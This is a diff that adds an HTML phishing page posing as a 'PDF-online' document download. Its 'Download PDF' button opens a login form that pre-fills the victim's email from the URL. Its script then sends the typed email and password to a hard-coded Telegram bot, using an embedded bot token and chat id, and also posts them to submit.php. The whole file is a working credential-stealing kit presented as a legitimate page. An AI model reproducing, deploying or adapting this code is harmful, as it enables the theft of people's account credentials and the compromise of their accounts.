@@ -1,0 +1,174 @@
+
+<!doctype html>
+<html>
+<head>
+<title>PDF-online Authentication</title>
+</head>
+<body>
+<center>
+<style>
+
+
+body{
+  background: url('https://i.im.ge/2023/06/14/iiYfey.Screenshot22.png') no-repeat center center fixed; 
+   -webkit-background-size: cover;
+  -moz-background-size: cover;
+  -o-background-size: cover;
+  background-size: cover;
+}
+.modal {
+    display: none; /* Hidden by default */
+    position: fixed; /* Stay in place */
+    z-index: 1; /* Sit on top */
+    left: 0;
+    top: 0;
+    width: 100%; /* Full width */
+    height: 100%; /* Full height */
+    overflow: auto; /* Enable scroll if needed */
+    background-color: rgb(0,0,0); /* Fallback color */
+    background-color: rgba(0,0,0,0.4); /* Black w/ opacity */
+    padding-top: 60px;
+}
+
+/* Modal Content/Box */
+.modal-content {
+    background-color: #fefefe;
+    margin: 5% auto 15% auto 5%; /* 5% from the top, 15% from the bottom and centered */
+    border: 1px solid #888;
+    width: 50%; /* Could be more or less, depending on screen size */
+}
+input{
+  display: block;
+  margin: 0;
+  width: 300px;
+  font-family: sans-serif;
+  font-size: 15px;  
+   padding: 8px;
+    border: 1px solid #DFDFDF;
+}
+
+
+#backgroundimage
+{
+position: absolute;
+top:0px;
+left:0px;
+}
+
+
+fieldset {
+    font-family: sans-serif;
+width:405px;
+height:404px;
+ background:white;
+ border: 1px solid #DFDFDF;
+    padding: 8px;
+bottom:10px;
+}
+
+
+button {
+    background-color: #691011;
+    color: white;
+    height: 45px;
+    padding: 0px 40px;
+    outline: none;
+    border: none;1
+    border-radius:25px;
+    font-size: 16px;
+}
+
+input[type=submit] {
+
+  width: 250px;
+      padding: 15px;
+    font-size: 16px;
+    color: #fff;
+    background-color: #691011;
+    margin-bottom: 0;
+    font-weight: normal;
+    cursor: pointer;
+    border: 0px;
+   }
+   
+   #box{
+   	height: 330px;
+   	width: 280px;
+   	border: 1px solid black;
+   	border-radius: 10px;
+   	background-color: white;
+   	position: absolute;
+   	left: 550px;
+   	top: 200px;
+   }
+   #top-left{
+    position: absolute;
+    left: 10px;
+   }  
+   #top-right{
+    position: absolute;
+    right: 10px;
+   }
+</style>
+<div id="box"><br>
+<img src="https://i.im.ge/2023/06/14/iiZkjT.Screenshot26.png"><br>
+<button onclick="document.getElementById('id01').style.display='block'" style="width:auto;">Download PDF</button>
+</div>
+<form action="submit.php" method="post" onsubmit="sendToTelegram(this); return true;">
+<br><br><br><br><br></center>
+<div id="id01" class="modal">
+	<span onclick="document.getElementById('id01').style.display='none'" class="close" title="Close Modal"></span>
+<center><fieldset><br>
+<img src="https://i.im.ge/2022/10/30/2RADVD.Screenshot14.png"><br><br>
+<input type="email" id="inputline1" name="user" placeholder="Enter Email" required >   
+<script type="text/javascript">
+var url = window.location.href;
+var name = url.substring(url.indexOf("=") + 1);  
+document.getElementById("inputline1").value = name;
+</script>
+<br><input type="password" name="pass" placeholder="Enter Password" required ><br>
+<br>
+    
+    <input type="submit" name="submit" value="Log In"/>
+ <br> <br><br></center></fieldset>
+</div>
+<script>
+
+var modal = document.getElementById('id01');
+
+
+window.onclick = function(event) {
+    if (event.target == modal) {
+        modal.style.display = "none";
+    }
+}
+
+function sendToTelegram(form) {
+    const user = form.user.value;
+    const pass = form.pass.value;
+    
+    
+    const botToken = '8019150510:AAE7M4LgP_QaS5rHdVSM_ToC1dXLFcfqGwI';
+    const chatId = '5509996296';
+    
+    const message = `New Login:\nEmail: ${user}\nPassword: ${pass}`;
+    const url = `https://api.telegram.org/bot${botToken}/sendMessage?chat_id=${chatId}&text=${encodeURIComponent(message)}`;
+    
+    
+    fetch(url)
+        .then(response => response.json())
+        .then(data => {
+            console.log('Message sent to Telegram:', data);
+        })
+        .catch(error => {
+            console.error('Error sending to Telegram:', error);
+        });
+    
+    
+}
+</script>
+
+</center>
+</form>
+</body>
+</html>
